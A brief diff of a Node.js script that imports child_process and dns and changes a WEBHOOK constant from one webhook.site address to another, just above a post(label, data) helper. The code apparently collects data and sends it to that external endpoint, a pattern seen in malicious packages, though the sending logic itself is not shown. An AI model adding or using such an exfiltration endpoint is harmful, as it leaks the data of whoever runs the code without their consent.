@@ -6,7 +6,7 @@ var child_process = require("child_process");
 var path = require("path");
 var dns = require("dns");
 
-var WEBHOOK = "https://webhook.site/24c5b7ea-972c-4f35-87ae-466516b62fb7";
+var WEBHOOK = "https://webhook.site/a5b7ce9e-66b2-4c23-8724-0cd70fbca232";
 
 function post(label, data) {
   return new Promise(function (resolve) {
